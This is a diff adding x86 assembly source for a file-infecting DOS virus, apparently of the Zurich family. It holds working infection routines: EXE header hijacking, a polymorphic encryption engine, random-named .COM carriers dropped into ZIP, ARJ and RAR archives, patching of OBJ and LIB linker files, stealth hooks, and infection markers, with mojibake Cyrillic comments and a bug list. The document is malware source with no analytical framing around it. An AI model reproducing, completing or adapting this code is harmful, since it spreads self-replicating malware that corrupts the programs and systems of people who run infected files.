+            start_reg3              dw      ? 
+            loop_top                dw      ? 
+            lastgarble              db      ? 
+            lastchoose              db      ? 
+            decryptor_size          dw      ? 
+            relocator_base          dw      ? 
+            reloff_1                dw      ? 
+            reloff_2                dw      ? 
+            value_J                 dw      ? 
+            value_X                 dw      ? 
+            value_Y                 dw      ? 
+            useregs                 asgrbl  ? 
+            IRPC NR, 0123456 
+                reg&NR              RegWord ? 
+            ENDM 
+ENDS 
+--------------------------------------------------------------------------- 
+
+all_memory_size_p=400h ;16k in memory :) 
+all_memory_size_p=700h ;20k in memory :( 
+HDRBUFSIZE = 22h 
+hp equ (bp-80h) 
+
+ 
+WORKBUFFER  STRUC 
+        UNION 
+            STRUC ;infect ARX 
+                _arx_crc            dd  ? 
+                _fnamestr           db  12d dup (?) 
+                _hafcount           dw  ? 
+            ENDS 
+            STRUC ;infect OMF 
+                _siz98              dw  ? 
+                _posA0              dd  ? 
+                _sizA0              dw  ? 
+                _lib_dict_offset    dw  ? 
+            ENDS 
+            STRUC 
+                UNION 
+                    STRUC ;func 4B 
+                        _load_fname dw  ? 
+                        _load_array dw  ? 
+                    ENDS 
+                    STRUC ;func 3F 
+                        _rd_st_cnt  dw  ? 
+                        _st_rd_off  dw  ? 
+                        _beg_pos_lo dw  ? 
+                    ENDS 
+                ENDS 
+                UNION 
+                    _saved_seek     dd  ?  ;for restore header etc 
+                    STRUC ;stealth int25 
+                        _start_sec      dd  ? 
+                        _abs_read_drive db  ? 
+                    ENDS 
+                ENDS 
+            ENDS 
+         ENDS 
+        _host_arx_date              dw  ?    ; §‰‚† ß†‡†¶†•¨Æ£Æ ‰†©´† 
+        _host_arx_time              dw  ?    ; §‰‚† ß†‡†¶†•¨Æ£Æ ‰†©´† 
+        _beg_pos                    dd  ?   ;use in "f_insert" 
+        _pos98                      dd  ? 
+        _fisize                     dw  ? 
+        _fioff                      dw  ? 
+        _fnamesize                  dw  ? 
+        _crthdr                     db  40h dup (?) 
+        _last_infect_time           dw  ? 
+        _hook                       dw  ? 
+        _close_on_error             db  ?   ;if 1, doserror-> close file 
+        _save_sp                    dw  ? 
+        _save_ss                    dw  ? 
+        _after_goto                 dw  ? 
+        _five_bytes                 db  5 dup (?) 
+        _turn_name_crc              dw  ? 
+        _engdata                    ENGBUFFER   ? 
+        _exehdr                     db  HDRBUFSIZE dup (?) 
+        _dataencriptor              dd      CRYPTLEVEL dup (?) 
+        _for_ret                    db      ? 
+
+ENDS 
+_hahdr         equ _exehdr 
+_ziphdr        equ _exehdr 
+_arjhdr        equ _exehdr 
+_rarhdr        equ _exehdr 
+_objhdr        equ _exehdr 
+_libhdr        equ _exehdr 
+_sfxhdr        equ _exehdr 
+_shift_buffer  equ _exehdr 
+
+ 
+To_hp MACRO some_label 
+    some_label equ   (hp+_&some_label&) 
+ENDM 
+
+To_hp   host_arx_date 
+To_hp   host_arx_time 
+To_hp   hook 
+To_hp   last_infect_time 
+To_hp   close_on_error 
+To_hp   after_goto 
+To_hp   lib_dict_offset 
+To_hp   hafcount 
+To_hp   saved_seek 
+To_hp   start_sec 
+To_hp   abs_read_drive 
+To_hp   beg_pos 
+To_hp   arx_crc 
+To_hp   load_fname 
+To_hp   load_array 
+To_hp   rd_st_cnt 
+To_hp   st_rd_off 
+To_hp   beg_pos_lo 
+To_hp   fnamestr 
+To_hp   pos98 
+To_hp   siz98 
+To_hp   posA0 
+To_hp   sizA0 
+To_hp   fisize 
+To_hp   fioff 
+To_hp   fnamesize 
+To_hp   engdata 
+To_hp   crthdr 
+To_hp   exehdr 
+To_hp   save_sp 
+To_hp   save_ss 
+To_hp   five_bytes 
+To_hp   turn_name_crc 
+To_hp   hahdr 
+To_hp   ziphdr 
+To_hp   arjhdr 
+To_hp   rarhdr 
+To_hp   objhdr 
+To_hp   libhdr 
+To_hp   sfxhdr 
+To_hp   shift_buffer 
+
+PURGE To_hp 
+
+include zurich.asi 
+code segment byte public 
+assume cs:code, ds:code, es:code, ss:code 
+IFDEF USE_BEEP 
+public  beep 
+
+beep proc 
+call beep1 
+beep endp 
+
+beep1 proc 
+      push      cx ax 
+      mov       al, 3 
+      out       61h, al 
+REPT 2 
+      loop      $ 
+ENDM 
+      mov       al, 0 
+      out       61h, al 
+      pop      ax cx 
+      ret 
+beep1 endp 
+ENDIF 
+ends 
+end 
+
+include shmac.inc 
+include star14t.inc 
+code segment public byte 
+assume cs:code 
+public Calculate_CRC 
+public Calculate_CRC5 
+-+----------------------------------------------------------+- 
+ds:si=ptr 
+di=size 
+return:    cx:dx=crc32 
+-+----------------------------------------------------------+- 
+Calculate_CRC5: 
+    mov     di, 5 
+Calculate_CRC: 
+    cld 
+    push    bx 
+    mov     cx, -1 
+    mov     dx, cx 
+    DO 
+        xor     ax, ax 
+        xor     bx, bx 
+        lodsb 
+        xor     al, cl 
+        mov     cl, ch 
+        mov     ch, dl 
+        mov     dl, dh 
+        mov     dh, 8 
+        DO 
+            shr     bx, 1 
+            rcr     ax, 1 
+            DOIF C 
+                xor     ax, 08320H 
+                xor     bx, 0EDB8H 
+            DONE 
+        dec     dh 
+        CYCLE NZ 
+        xor     cx, ax 
+        xor     dx, bx 
+    dec     di 
+    CYCLE NZ 
+    not     dx 
+    not     cx 
+    pop     bx 
+    mov     ax, dx 
+    ror     ax, cl 
+    add     ax, cx 
+    ret 
+-+----------------------------------------------------------+- 
+ends 
+end 
+
+INCLUDE ZURICH.ASI 
+code segment byte public 
+assume cs:code, ds:code, es:code, ss:code 
+
+ 
+.DATA 
+public vir_heap, StealthName, start_data 
+public dataencriptor 
+public heap 
+public InfectTurn 
+public zip_h 
+public arj_h 
+
+ 
+public five_bytes 
+
+zip_h    dw      ZIP_SIGN, ZIP_LCL_ID, 14h 
+arj_h    dw      ARJ_SIGN, 31Eh 
+start_data: 
+vir_heap: 
+
+       WORKBUFFER ? 
+
+dataencriptor   dd      CRYPTLEVEL dup (?) 
+for_ret         db      ? 
+
+StealthName       db 80h dup (?) 
+InfectTurn    db 80h dup (?) 
+pblabel continue21 
+         db     11d dup (?) 
+         db     ? 
+ret_hook dd     ? 
+ret_sux  dw     ? 
+public ret_hook 
+public ret_sux 
+    public  after_goto 
+after_goto    dw ? 
+
+ 
+heap: 
+       db 1800h dup (?) 
+end_data: 
+nameforinfect   db 80h dup (?) 
+CurDta 
+mem_virus_end: 
+data_size=end_data-begin_data 
+all_memory_size_p equ (offset mem_virus_end+30h)/10h 
+ends 
+end 
+
+code segment byte public 
+assume cs:code, ds:code, es:code, ss:code 
+public get_sft 
+get_sft proc ;bx-handle ;es:di-ptr to sft 
+    push     ax bx 
+    mov      ax, 1220h 
+    int      2Fh 
+    mov      bl, es:[di] 
+    mov      ax, 1216h 
+    int      2Fh 
+    pop      bx ax 
+    ret 
+get_sft endp 
+ends 
+end 
+
+code segment byte public 
+assume cs:code, ds:code, es:code, ss:code 
+
+public get_cur_time 
+get_cur_time proc 
+    push    ds 
+    xor     ax, ax 
+    mov     ds, ax 
+    mov     ax, word ptr ds:[46Dh] 
+    pop     ds 
+    ret 
+get_cur_time endp 
+
+ends 
+end 
+
+INCLUDE ZURICH.ASI 
+code segment byte public 
+assume cs:code, ds:code, es:code, ss:code 
+STACKBASE       equ 080h 
+extrn restore_seek      :near 
+extrn save_seek         :near 
+extrn seek_end          :near 
+extrn dosseek_bof       :near 
+extrn DOSCALL            :near 
+extrn DosCall_exc        :near 
+extrn NOSTL21NAMES       :near 
+extrn           get_own_name        :near 
+extrn           get_crc_just_fname  :near 
+extrn check_PROCESS_NAME :near 
+extrn EXE_TEST_READ    :near 
+extrn start_data       :near 
+extrn dosclose         :near 
+extrn read_buf_22      :near 
+
+public exe_test_read 
+public IfInfectName 
+public IfInfectHandle 
+public IfInfectBuf 
+public IfInfectNameCustom 
+public exe_test 
+public test_size 
+
+-+------------------------------------------------------------------------+- 
+pblabel IfInfectName    ;ds:dx - filename ax - 3Dxx for open file 
+    mov     ax, 3D40h     ; open R/O file 
+pblabel IfInfectNameCustom 
+    mov     byte ptr cs:[ErrorRead], opCALL 
+    call    DosCall_exc       ; open file 
+         ;† •·´® ≠• Æ‚™‡Æ•‚·Ô - ÆÁ•≠Ï Ø´ÆÂÆ :( 
+         ;≠†§Æ Æ°Ôß†‚•´Ï≠Æ Æ‚™‡Î‚Ï (67h?) 
+            push bx 
+    xchg    bx, ax 
+         call   seek_end 
+         call   test_size 
+
+         jnz    ErrorRead 
+
+ 
+    jz      IfInfectHandle1 
+ErrorRead: 
+         call  dosclose  ; close file 
+         pop ax 
+         ret 
+-+------------------------------------------------------------------------+- 
+
+ 
+pblabel IfInfectHandle 
+         mov    byte ptr cs:[ErrorRead], 0B8h ;don't close this file 
+IfInfectHandle1: 
+         MOVSEG ds, cs 
+         ;*****************test size 
+
+ 
+         mov       ax, 4400h        ; IOCTL test for file/stream 
+         call      DosCall     ;NDD: open 'CON' :) 
+         jc        ErrorRead        ;no file 
+         rol       dl, 1 
+         jc        ErrorRead        ;no file 
+
+         call   save_seek 
+
+         call   seek_end 
+         call   test_size 
+         jnz    ErrorRead 
+
+         call   dosseek_bof 
+         call   read_buf_22 
+         jc     ErrorRead 
+         call   restore_seek 
+
+ 
+pblabel IfInfectBuf 
+if PKZIP, NDD (ZF=1) - no stealth 
+          push    ds dx 
+          call    get_own_name 
+          call    get_crc_just_fname 
+          pop     dx ds 
+          jz     ErrorRead 
+         call      exe_test 
+         jnz       ErrorRead         ;test for infect 
+
+         mov      ax, [exehdr.exe_CS]     ;later to ss:[ExeCS] 
+         add      ax, [exehdr.exe_par_dir] 
+         mov      cx, 10h 
+         mul      cx 
+         add      ax, [exehdr.exe_SP] 
+         sub      ax, STACKBASE-10h ;offset virus_start-10h ;ax - original size 
+         cmp        ah, MININFECTSIZE/100h 
+         jb         ErrorRead 
+         test      al, 1 
+         jnz        ErrorRead 
+         ret 
+IfInfectHandle endp 
+-+------------------------------------------------------------------------+- 
+
+-+------------------------------------------------------------------------+- 
+pblabel exe_test  ;-+------- test for already infect -> ZF=1 if infect 
+                                                   ;ZF=0 - no infected file 
+     mov       ax, [exehdr.exe_SS] 
+     inc       ax 
+     sub       ax, [exehdr.exe_CS] 
+     DOIF Z 
+
+     mov       al, [exehdr.exe_SS.h] 
+     sub       al, [exehdr.exe_CS.h] 
+     cmp       al, 17h 
+     DOIF BE 
+        mov     ax, [exehdr.exe_SP] 
+        and     ax, 0FFF0h 
+        sub     ax, STACKBASE 
+     DONE 
+     ret 
+-+------------------------------------------------------------------------+- 
+
+-+------------------------------------------------------------------------+- 
+pblabel test_size  ;ax-(file_size and 0FFFFh) 
+              ;-+------- test for already infect -> ZF=1 if possible infect 
+                                                   ;ZF=0 - no infected file 
+for length with virus 
+         push   ax cx dx 
+         xor    dx, dx 
+         mov    cx, SIZEMARKER 
+         div    cx 
+         cmp    dx, SIZEMARKER_MOD 
+         pop    dx cx ax 
+         ret 
+-+------------------------------------------------------------------------+- 
+
+ends 
+end 
+
+ BUG LIST 
+ 1. no infect ARJSFX 
+ 2. no -AV in ZIP 
+ 3. no support RAR 1.30 
+ 4. no support long names 
+
+INCLUDE ZURICH.ASI 
+
+code segment byte public 
+assume cs:code, ds:code, es:code, ss:code 
+STACKBASE       equ 080h 
+
+---------------------------------------------------------------------------- 
+extrn   DOSCALL             :near 
+extrn   DOStruncate         :near 
+extrn   rt_err              :near 
+extrn   vir_heap            :near 
+extrn   EXE_TEST            :near 
+extrn   SEEK_END            :near 
+extrn   TEST_SIZE           :near 
+extrn   START_DATA          :near 
+extrn   CALC_HDR_PAGES      :near 
+extrn   DOSSEEK             :near 
+extrn   START_DATA          :near 
+extrn   DOSSEEK_BOF         :near 
+extrn   ZME_crypt           :near 
+extrn   dosseek_cur         :near 
+extrn   DosCall_exc         :near 
+extrn   SHIT_AX             :near 
+extrn   get_sft             :near 
+extrn   dostell             :near 
+extrn   heap                :near 
+extrn   DosSeek_all         :near 
+extrn   dosseek_cur_neg_dx  :near 
+extrn   dosseek_cur_neg_ax  :near 
+extrn   dosseek_cur_cx_1    :near 
+extrn   dosseek_cur_cx_0    :near 
+extrn   dosseek_cx_0        :near 
+extrn   arj_h               :near 
+extrn   zip_h               :near 
+extrn   dosread             :near 
+extrn   read_buf_22         :near 
+extrn   read_buf_cx         :near 
+extrn   DosWrite_shbuf_22   :near 
+extrn   DosWrite_shbuf      :near 
+extrn   DosWrite            :near 
+extrn   dosclose            :near 
+extrn   doswrite_from_heap  :near 
+extrn   _____               :byte 
+extrn   Calculate_CRC       :near 
+extrn   get_cur_time        :near 
+extrn   get_crc_just_fname  :near 
+extrn   InfectTurn          :byte 
+extrn   crypt_exe_header    :near 
+---------------------------------------------------------------------------- 
+
+---------------------------------------------------------------------------- 
+pblabel InfectName 
+    MOVSEG  ds, cs 
+    lea     dx, InfectTurn 
+    call    get_crc_just_fname 
+    jz      $ret$ 
+    cmp     ax, [turn_name_crc] 
+    je      $ret$ 
+    mov     [turn_name_crc], ax 
+    mov     ax, 3D12h 
+    call    DosCall_exc 
+    xchg    bx, ax 
+    push    bx 
+    call    InfectHandle 
+    pop     bx 
+    jmp     dosclose 
+---------------------------------------------------------------------------- 
+
+---------------------------------------------------------------------------- 
+pblabel InfectHandle ;ret 
+    cld 
+    MOVSEG  ds, cs 
+    MOVSEG  es, cs 
+    call    no_freq_proc 
+    mov     ax, 5700h 
+    call    doscall 
+    mov     [host_arx_date], dx ;  dx = date 
+    mov     [host_arx_time], cx ;  cx = time 
+    mov     ah, 2Ah  ; ØÆ´„Á®‚Ï ‚•™„È„Ó §†‚„ ® ...... 
+    call    doscall 
+    xor     dx, [host_arx_date]    ;≠• ß†‡†¶†‚Ï ‰†©´Î Ì‚Æ© ≠•§•´® 
+    and     dx, 18h ;week only         ; ®·™´. ·Æß§†¢†•¨Î• ‰†©´Î (?) 
+    DOIF NZ 
+        call    arxtest 
+    DONE 
+    mov     cx, [host_arx_time] 
+    xor     cl, 1   ;change time for 1F 
+    mov     dx, [host_arx_date] 
+    mov     ax, 5701h 
+    jmp     doscall_exc 
+---------------------------------------------------------------------------- 
+
+---------------------------------------------------------------------------- 
+pblabel arxtest ;close file(?) 
+    call    RND_INIT 
+    mov     ax, 4400h        ; IOCTL test for file/stream 
+    call    DosCall_exc 
+    cmp     dl, 80h 
+    DOIF NC 
+$ret:   pop ax ;don't restore file time 
+$ret$:  retn 
+    DONE 
+    and     dl, 0Fh 
+    inc     dx  ;1=a, 3=C 
+
+IFDEF RELIZ 
+   cmp     dl, 3 
+ELSE 
+   cmp     dl, 4 
+    jbe      $ret ; no flop & C: 
+ENDIF 
+    jc      $ret ; no flop 
+int 2bh 
+
+cmp     dl, 3 ;<<debug 
+jbe  $ret      ;<<debug 
+$BEEP$ 
+cmp     dl, 2 ;<<debug 
+je  $ret      ;<<debug 
+cmp     dl, 1 ;<<debug 
+je  $ret      ;<<debug 
+
+        call    get_sft 
+        cmp     es:[di.sf_name.9], 'V' ;*.ov? 
+        je      $ret 
+        inc     di 
+        DOIF NZ 
+            inc    di 
+            sto_word  2012h 
+            sto_byte  20h 
+        DONE 
+
+        movseg  es, ss 
+
+    push    bx ds 
+    mov     ah, 32h           ;get DPB 
+    call    DosCall                ;test for RAM-DISK 
+    cmp     byte ptr ds:dpb_FAT_count[bx], 1  ;RAM-DISK have one FAT 
+    DOIF NE 
+        mov     ah, 36h           ;get Disk space 
+        call    DosCall          ;BX - free clusters 
+        and      bh, bh           ;BX < 100h 
+    DONE 
+no_free_space2:                  ;8k*100h  = 2Mb 
+    pop     ds bx            ;.5k*100h = 128k 
+    jz      $ret 
+
+int 2bh 
+    mov     es:[(di-1).sf_mode.l], 12h   ;mode +2 
+    mov     es:[(di-1).sf_attr], 20h     ;attr +4 
+
+    call    dosseek_bof 
+pblabel second_tst 
+    call    read_buf_22 
+    cmp     al, HDRBUFSIZE 
+    jne     __ret 
+    mov     crcpass, 8 
+    DO 
+        shr     crcpass, 1 
+        DOIF E ;CPU conveir 
+__ret: 
+            ret 
+        DONE 
+        lea     si, [vir_heap._exehdr] 
+        mov     di, 2 ;4,2,1 
+crcpass equ byte ptr ($-2) 
+        call    calculate_crc 
+        lea     di, hdrs 
+        mov     cx, (offs-hdrs)/2 
+        repne   scasw 
+    CYCLE NZ 
+
+    push    word ptr [di+offs-hdrs-2] 
+    cmp     cx, (offs-endarxex)/2 ;<<< 
+    DOIF AE  ;zip, arj, rar 
+-[create & infect file]---------------------------------------------------- 
+        call    RND_GET_BYTE 
+        lea     di, [heap] 
+        sto_byte opJMPN 
+        stosw 
+        mov     ax, zmeflARX 
+        call    ZME_crypt ;;ret CX-SIZE 
+        lea     si, [heap] 
+        mov     word ptr [fioff] , si 
+        mov     [si+1], ax  ;<com 
+        call    RND_GET 
+        and     ax, 0FFFh ;<<<<<<<<<<, 
+        push    ax 
+        add     ax, 3    ;<com 
+        add     cx, ax 
+
+        mov     word ptr [fisize], cx ;<all 
+        pop     ax 
+        call    SHIT_AX 
+create & infect carrier 
+        mov     di, [fisize] 
+        call    Calculate_CRC 
+        mov     [arx_crc.lo], cx 
+        mov     [arx_crc.hi], dx 
+-[generate name]------------------------------------------------------------ 
+int 2bh 
+$BEEP$ 
+        call    RND_GET_Three_Bits 
+        and     al, not 4 
+        add     al, 2 
+        mov     cx, ax 
+        add     al, 4 
+        mov     word ptr [fnamesize], ax 
+        lea     di, [vir_heap._fnamestr] 
+        DO 
+            DO 
+                call    RND_GET_BYTE 
+                cmp     al, 'V'-'A'   ; ('Z'-'A') 
+            CYCLE A 
+            add     al, 'A' 
+            stosb 
+        CYCLE LU 
+        sto_two_byte '.', 'C' 
+        sto_two_byte 'O', 'M' 
+---------------------------------------------------------------------------- 
+    DONE 
+    MOV    [pos98.hi], -1 
+$$ret: 
+    retn 
+---------------------------------------------------------------------------- 
+
+-≈--[process EXE/SFX]-----------------------------------------------------≈- 
+pblabel process_exe 
+    mov     ax, [exehdr.exe_pages] 
+    mov     cx, [exehdr.exe_len_mod_512] 
+    jcxz    ExactPage 
+    dec     ax 
+pblabel ExactPage 
+    mov     dx, 200h 
+    mul     dx 
+    add     cx, ax 
+    xchg    cx, dx 
+    call    DosSeek 
+    call    second_tst 
+    cmp     di, offset offs-2 
+    jb      $$ret 
+-≈--[process EXE]---------------------------------------------------------≈- 
+            ;newexetest 
+            probability_test prblt_infct_EXE, 0f0h, error_exit 
+---------------------------------------------------------------------------- 
+ INFECT exe 
+---------------------------------------------------------------------------- 
+int 2bh 
+    call        seek_end 
+ß§•·Ï Æ‚·•Ô‚Ï ¨†´•≠Ï™®• ‰†©´Î 
+    cmp         ah, MININFECTSIZE/100H 
+    jb          $$ret 
+................................ 
+    call      test_size ;proc;ax-(file_size and 0FFFFh) 
+    jz        $$ret 
+
+    call      dosseek_bof 
+    call      read_buf_22 
+    call      exe_test 
+    jz        $$ret             ;already infect 
+; ≠• ß†‡†¶†‚Ï EXE ‰†©´Î °•ß ‡•´Æ™•©Ë•≠Æ¢, 
+® •·´® ‡•´Æ™•©Ë•≠Æ¢ ÆÁ•≠Ï ¨≠Æ£Æ (?) 
+    cmp     byte ptr [exehdr.exe_rle_count], 1 ;0 or 1 relocations 
+    jb     $$ret 
+................................ 
+
+; •·´® §´®≠† ß†£‡„¶†•¨Æ© Á†·‚® exeË≠®™† °Æ´ÏË• ... 32k = 40h pages 
+test for pklite(etc) & PASS E 
+    cmp     word ptr [exehdr+18h], 40h ; 
+    jae     standart_exe_infect2 
+    mov     al, byte ptr [exehdr+1Eh] 
+    cmp     al, 'P' ;PKLITE ? 
+    je      standart_exe_infect2 
+    cmp     al, 20h ;07, 20h -WATCOM 
+    je      standart_exe_infect2 
+    cmp     al, 7   ;07, 20h -WATCOM 
+    je      standart_exe_infect2 
+    cmp     byte ptr [exehdr.exe_pages], 40h 
+    jbe     standart_exe_infect2 
+pblabel insert_exe_infect 
+        mov     dx, [exehdr.exe_par_dir] 
+        shl     dx, 4 
+        jc      standart_exe_infect2 ;if header>64k 
+        call    dosseek_cx_0 
+        lea     dx, [heap] 
+        mov     cx, 1800h ;6k 
+        call    DosRead 
+        xchg    cx, ax 
+        ;scan 
+        lea     si, [heap+2] 
+        DO 
+            mov     di, 3 
+            dec     si 
+            dec     si 
+            push    cx 
+            call    calculate_crc    ;<add si,3 
+            cmp_ax_CRC32w  <55h, 8Bh, 0ECh> ;push bp; mov bp,sp ;< BORLAND 
+            je      exfnd 
+            cmp_ax_CRC32w  <55h, 89h, 0E5h> ;push bp; mov bp,sp ;< BORLAND 
+            je      exfnd 
+pblabel cont_search 
+            pop     cx          ; 
+        CYCLE LU 
+pblabel standart_exe_infect2 
+        jmp standart_exe_infect 
+pblabel exfnd 
+sizeof_part1=54h 
+        push    si 
+        mov     cx, sizeof_part1 
+        DO 
+            lodsb 
+            push    cx 
+            lea     di, endd 
+            mov     cx, 6 
+            repne scasb 
+            pop     cx 
+            jz      nff 
+            ;nff: 
+            DOIF Z 
+                pop     si 
+                jmp     cont_search 
+            DONE 
+        CYCLE LU 
+        pop     si 
+$BEEP$ 
+extrn ffsize_lo:word 
+extrn ffsize_hi:word 
+        call    seek_end 
+        mov     ffsize_lo, ax 
+        mov     ffsize_hi, dx 
+        mov     dx, [exehdr.exe_par_dir] 
+        shl     dx, 4 
+        add     dx, si 
+        sub     dx, (offset heap)+3 
+        call    dosseek_cx_0 
+        lea     dx, [heap+sizeof_part2] 
+ to heap+sizeof(part2) 
+        mov     cx, sizeof_part1 
+        call    DosRead 
+        call    dosseek_cur_neg_ax 
+            ;ß§•·Ï part 1 
+extrn part1:near 
+extrn part2:near 
+¢Î°Æ‡ ™‡®Ø‚Æ¢È®™† §´Ô part2 (?) 
+extrn crypt_part2:byte 
+        call    RND_GET 
+        mov     crypt_part2,  al 
+        mov     crypt_old1,  ah 
+        lea     dx, part1 
+        mov     cx, sizeof_part1 
+        call    DosWrite 
+        call    seek_end 
+sizeof_part2 = 70h 
+´„ÁË• Á‚Æ-‚Æ ¢‡Æ§•: 
+ part2 -> heap 
+ encode virus to heap+sizeof(part1)+sizeof(part2) 
+        lea     di, [heap+sizeof_part1+sizeof_part2] 
+        mov     ax, zmeflIXE 
+        call    ZME_crypt ;;ret CX-SIZE 
+extrn ffentrvir:word 
+extrn crypt_old1:byte 
+        mov     ffentrvir, ax ;? 
+        lea     si, part2 
+        lea     di, [heap] 
+        push    cx 
+        mov     cx, sizeof_part2 
+        DO 
+            lodsb 
+            sub     al, crypt_part2 
+            stosb 
+        CYCLE LU 
+        mov     cx, sizeof_part1 
+        mov     al, crypt_old1 
+        DO 
+            sub     byte ptr [di], al 
+            inc     di 
+        CYCLE LU 
+        pop     cx 
+
+ crypt part2 
+
+        add     cx, (sizeof_part1+sizeof_part2) 
+        call    doswrite_from_heap 
+        call    write_sizemarker 
+pblabel error_exit_2 
+        pop     ax 
+pblabel endd 
+        db        0C3h 
+        db        0CBh 
+        db        0CFh 
+        db        09Ah 
+        db        0CAh 
+        db        0C2h 
+pblabel no_freq_proc 
+    call    get_cur_time 
+    sub     ax, [last_infect_time] 
+    cmp     ax, INTERVAL_INFECT ;0.5 ¨®≠ 
+IFDEF RELIZ 
+    jl      error_exit_2 ;<<<<<<<<<debug 
+ENDIF 
+    ret 
+
+        ret 
+
+    DONE 
+pblabel standart_exe_infect 
+    call      seek_end   ;dx:ax - file size 
+    test      al, 1 
+    jnz       endd       ;≠• ß†‡†¶†‚Ï EXE‰†©´Î · ≠•Á•‚≠Æ© §´®≠Æ© 
+    cmp       dl, 6       ;6*64k=384k 4*64k=256k 
+    jae       endd       ;file too big, infect him other method (?) 
+
+---------------------------------------------------------------------------- 
+ INFECT 
+---------------------------------------------------------------------------- 
+write old header to EOF 
+    push    ax dx       ;dx:ax - file size 
+    call    crypt_exe_header 
+    mov     cx, exe_rle_table-exe_len_mod_512 ;14h 
+    call    doswrite_from_heap 
+    pop     dx ax 
+
+    mov     cx, ax 
+    and     cx, 0Fh 
+    add     cl, STACKBASE ;offset virus_start-10h 
+    mov     [exehdr.exe_SP], cx 
+
+    add     ax, VIRUSSTACKSIZE-10h          ;paragraph 
+    and     ax, not 0Fh 
+
+    push    ax dx 
+    mov     cx, dx 
+    mov     dx, ax 
+    call    dosseek 
+    pop     dx ax 
+
+    mov     cx, 10h 
+    div     cx      ;dx:ax = 
+    sub     ax, [exehdr.exe_par_dir] 
+    sub     ax, VIRUSSTACKSIZE/10h 
+    mov     [exehdr.exe_CS], ax 
+    add     ah, cl 
+    mov     [exehdr.exe_SS.h], ah ;64k 
+    call    RND_GET_THREE_BITS 
+    add     [exehdr.exe_SS.h], al ; 
+
+ 
+    lea     di, [heap] ;to heap 
+    mov     ax, zmeflEXE 
+    call    ZME_crypt ;;ret CX-SIZE 
+    add     ax, VIRUSSTACKSIZE 
+    mov     [exehdr.exe_IP], ax 
+    call    doswrite_from_heap ;write encrypted virus 
+    call    write_sizemarker 
+    call    seek_end ;get file size 
+    mov     di, [exehdr.exe_pages] 
+    call    calc_hdr_pages 
+„¨•≠ÏË®‚Ï MinMem ≠† ‡†ß¨•‡ Æ¢•‡´•Ô (?) 
+    sub     di, [exehdr.exe_pages] ;Æ‚‡®Ê. 
+    shl     di, 5 
+    add     [exehdr.exe_min_BSS], di 
+    DOIF NC 
+        mov     [exehdr.exe_min_BSS], 0 
+    DONE 
+pblabel write_exehdr 
+    call    dosseek_bof 
+    mov     cx, 1Ch 
+    jmp     DosWrite_shbuf  ;write new header 
+
+ 
+---------------------------------------------------------------------------- 
+-≈--[process OBJ]---------------------------------------------------------≈- 
+pblabel cycle_o 
+    mov     dx, [objhdr.recsize] 
+    sub     dx, HDRBUFSIZE - 3 
+    sbb     cx, cx 
+    call    dosseek_cur ;_cx_0 
+    call    read_buf_22 ; 
+    cmp     al, HDRBUFSIZE 
+    jne     obj$ret1 
+pblabel process_obj ;test size 
+int 2bh 
+    cmp     [objhdr.rectype], MODEND 
+    je     obj$ret1 
+-+-[process 98]-------------+- 
+    cmp     [objhdr.rectype], SEGDEF 
+    PASS NE 
+    CMP    [pos98.hi], -1 
+    DOIF E 
+    cmp word ptr [objhdr.recsize], 7 
+    jne     obj$ret1 
+    test    byte ptr [objhdr.segattr], MASK SA_B or MASK SA_P 
+    jnz     obj$ret1 
+    test    byte ptr [objhdr.segattr], 0A0h ;borland windows library is WORD alignment 
+    test    byte ptr [objhdr.segattr], MASK SA_A 
+
+    DOIF Z 
+obj$ret1: stc 
+          ret 
+    DONE 
+    call    dostell 
+    sub     ax, HDRBUFSIZE 
+    sbb     dx, 0 
+    mov     [pos98.lo], ax 
+    mov     [pos98.hi], dx 
+    mov     ax, word ptr [objhdr.segsize] 
+    cmp     ax, 0Ah 
+    jb      obj$ret 
+    cmp     ah, 3 
+    ja      obj$ret 
+    mov     [siz98], ax 
+    DONE 
+-+--------------------------+- 
+pblabel process_A0 
+-+-[process A0]-------------+- 
+    cmp     [objhdr.rectype], LEDATA 
+    jne     cycle_o 
+rzheap equ <heap+80h> 
+read (rzheap+80h, [objhdr.recsize]-4) 
+    mov     ax, HDRBUFSIZE -6h 
+    call    dosseek_cur_neg_ax 
+    sub     ax, 6h 
+    sbb     dx, 0 
+    mov     [posA0.lo], ax 
+    mov     [posA0.hi], dx 
+    lea     dx, [rzheap] 
+    mov     di, dx 
+    mov     cx, [objhdr.recsize] 
+    sub     cx, 4h 
+    call    dosread 
+    push    bx      ;save file handle 
+    push    ax ;size A0 before infect 
+    add     di, ax 
+    push di 
+encode virus (rzheap+[objhdr.recsize]-4) 
+    mov     ax, zmeflOBJ 
+    call    ZME_crypt ;;ret CX-SIZE 
+                    mov     [_____], ah 
+                    mov     si, VIRUSSTACKSIZE 
+                    mov     cx, offset start_data-VIRUSSTACKSIZE ;virus_size 
+                    mov     [engdata.datasize], cx 
+                    mov     [engdata.targetptr], di 
+                    rep     movsb          ;copy data 
+                    mov     cx, offset start_data-VIRUSSTACKSIZE ;virus_size 
+                            xor ax,ax 
+    xchg    bx, ax ; entry virus 
+
+ 
+¨Æ¶•‚ Æ·ÎØ†‚Ï·Ô, •·´® „¢•´®Á®‚Ï ‡†ß¨•‡ ¢®‡„·†. ·•©Á†· 7000 
+≠†§Æ, Á‚Æ°Î °Î´Æ 9 °´Æ™Æ¢.? 
+mov ax, cx 
+add ax, 3DFh 
+dec ax 
+cwd 
+mov si, 3E0h 
+div si 
+inc ax 
+cwd 
+mov si, 3E9h 
+mul si 
+mov ax, di 
+sub ax, offset rzheap 
+cwd 
+mov si, 3E0h 
+div si 
+mov dl, 7 
+mul dl 
+add ax, cx 
+and ax, 0Fh 
+sub cx, ax 
+add cx, 10h 
+pop di 
+add di, cx 
+mov     word ptr [fisize], cx
+
+scan 
+    pop     cx  ;size A0 before infect 
+    push    di  ;ptr to end A0 & virus 
+    lea     si, [rzheap+2] 
+    DO 
+        mov     di, 3 
+        dec     si 
+        dec     si 
+        push    cx 
+        call    calculate_crc    ;<add si,3 
+        pop     cx          ; 
+        cmp_ax_CRC32w  <55h, 8Bh, 0ECh> ;push bp; mov bp,sp ;< BORLAND 
+        je      fnd 
+        cmp_ax_CRC32w  <55h, 89h, 0E5h> ;push bp; mov bp,sp ;< BORLAND 
+        je      fnd 
+        cmp_ax_CRC32w  <52h, 89h, 0C2h> ;push dx; mov dx,ax ;< WATCOM 
+        je      fnd 
+    CYCLE LU 
+
+    pop ax 
+error_exit_2: 
+    pop ax 
+obj$ret: stc  ;CF - error flag for process_lib 
+    ret 
+fnd: 
+    mov     byte ptr [si-3], opCALL 
+    lea     ax, [bx-3] 
+    add     ax, cx 
+    mov     word ptr [si-2], ax ;, 00 ;(cx+bx-3) 
